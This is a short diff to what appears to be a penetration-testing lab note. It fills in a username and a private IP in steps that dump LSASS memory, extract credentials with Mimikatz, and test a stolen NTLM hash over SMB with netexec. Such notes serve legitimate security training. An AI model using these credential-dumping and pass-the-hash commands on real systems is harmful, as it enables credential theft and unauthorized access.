@@ -149,7 +149,7 @@ whoami /priv
 2. Navigate to the **Details** tab.
 3. Locate `lsass.exe`.
 4. Right-click → **Create dump file**.
-5. Note the path (usually `C:\Users\<User>\AppData\Local\Temp\lsass.DMP`).
+5. Note the path (usually `C:\Users\forend\AppData\Local\Temp\lsass.DMP`).
 6. Transfer the `.DMP` file to your attack machine and process it with Mimikatz (`sekurlsa::minidump`).
 
 ---
@@ -165,7 +165,7 @@ whoami
 
 # If using LSASS Dump
 # Verify the extracted hash works via NetExec or Evil-WinRM
-netexec smb <TARGET_IP> -u <USERNAME> -H <EXTRACTED_NTLM_HASH>
+netexec smb 172.16.5.25 -u forend -H <EXTRACTED_NTLM_HASH>
 ```
 
 > [!SUCCESS]  
